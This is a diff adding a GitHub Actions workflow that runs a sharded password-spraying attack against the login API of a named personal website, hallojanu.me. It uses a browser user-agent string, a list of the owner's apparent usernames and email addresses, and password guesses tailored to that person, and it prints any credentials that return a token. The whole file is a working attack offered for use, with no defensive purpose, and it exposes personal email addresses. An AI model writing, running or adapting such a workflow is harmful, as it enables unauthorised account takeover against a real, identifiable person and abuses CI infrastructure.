@@ -1,0 +1,33 @@
+name: spray-portfolio
+
+on:
+  workflow_dispatch:
+
+jobs:
+  spray:
+    runs-on: ubuntu-latest
+    timeout-minutes: 60
+    strategy:
+      max-parallel: 8
+      matrix:
+        shard: [1, 2, 3, 4, 5, 6, 7, 8]
+    steps:
+      - name: Spray hallojanu.me logins
+        run: |
+          UA="Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+          echo "ip: $(curl -s https://api.ipify.org)"
+          USERS=(admin januarsyahakbar791@gmail.com admin@hallojanu.me janu januarsyah hafidz redaksi janu@ugm.ac.id januarsyah901)
+          PASSES=(admin123 admin1234 admin12345 admin123456 admin1234567 password123 Password123 password1 janu123456 januarsyah januarsyahakbar januarsyahakbar791 TRPL2026 trpl2026 ugm2026 ugm2025 hallojanu hallojanu2026 sampaimana portofolio portofolio2026 admin@123 root123456 123456789 qwerty12345 januariee januaryeastwood mrfroglab apd2026_pdu PduMigas2026)
+          for u in "${USERS[@]}"; do
+            for p in "${PASSES[@]}"; do
+              r=$(curl -s --max-time 10 -X POST https://hallojanu.me/api/auth/login \
+                -H "Content-Type: application/json" -H "User-Agent: $UA" \
+                -d "{\"username\":\"$u\",\"password\":\"$p\"}")
+              code=$(echo "$r" | python3 -c "import json,sys; print(json.load(sys.stdin).get('token',''))" 2>/dev/null)
+              if [ -n "$code" ] && [ "$code" != "None" ]; then
+                echo "HIT shard${{ matrix.shard }}: $u / $p => $code"
+              fi
+            done
+            sleep 2
+          done
+          echo "spray shard${{ matrix.shard }} done"
